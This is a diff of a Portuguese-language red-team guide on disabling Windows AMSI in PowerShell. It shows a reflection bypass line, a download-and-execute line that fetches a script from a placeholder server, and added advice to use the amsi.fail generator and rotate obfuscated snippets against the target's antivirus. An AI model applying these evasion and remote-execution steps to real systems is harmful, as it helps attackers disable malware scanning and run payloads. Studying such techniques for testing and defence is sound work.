@@ -91,7 +91,7 @@ $campo.SetValue($null, $true)        # a partir daqui, este processo não consul
 ```
 {% endcode %}
 
-Por que as versões que circulam parecem ilegíveis: **o texto do bypass também passa pelo AMSI antes de rodar**. Os nomes `AmsiUtils` e `amsiInitFailed` são assinaturas conhecidas, então são montados caractere por caractere em tempo de execução. A técnica é a mesma há anos; o que muda é a camuflagem.
+Por que as versões que circulam parecem ilegíveis: **o texto do bypass também passa pelo AMSI antes de rodar**. Os nomes `AmsiUtils` e `amsiInitFailed` são assinaturas conhecidas, então são montados caractere por caractere em tempo de execução. A técnica é a mesma há anos; o que muda é a camuflagem. É essa camuflagem que geradores como o [amsi.fail](https://amsi.fail/) automatizam, como mostra a prática logo abaixo.
 
 | Limite | Por quê |
 |---|---|
@@ -110,6 +110,10 @@ iex (New-Object Net.WebClient).DownloadString('http://<seu servidor>/amsi.txt')
 ```
 
 Não vale a pena decorar o texto: ele muda sempre que a versão em circulação passa a ser reconhecida. O que não muda é o uso. Aplique no começo da sessão, antes de carregar qualquer script ofensivo, e de novo em cada processo de PowerShell novo, inclusive nos que um script abre por conta própria.
+
+Também não é preciso escrever a camuflagem à mão. O [amsi.fail](https://amsi.fail/) é um gerador público: a cada clique ele devolve um trecho de PowerShell diferente, já ofuscado, que quebra ou desliga o AMSI **do processo atual**. Dá para escolher a técnica (a do indicador `amsiInitFailed`, explicada acima, é uma delas; outras alteram a função `AmsiScanBuffer` direto na memória) ou deixar que ele sorteie uma, e o botão *Generate Encoded* entrega o mesmo trecho codificado em base64.
+
+Três cuidados ao usar. O site é público, então os trechos que ele gera também viram assinatura com o tempo: se um for bloqueado, gere outro ou troque de técnica. Teste antes em uma máquina sua, com o mesmo antivírus do alvo. E os limites da tabela acima continuam valendo: o trecho serve para a sessão em que foi executado, não para programas .NET nem para processos novos.
 
 Para saber se o AMSI está ativo em uma sessão, digite uma string que o antivírus conhece. Se for bloqueada, ele está ativo:
 
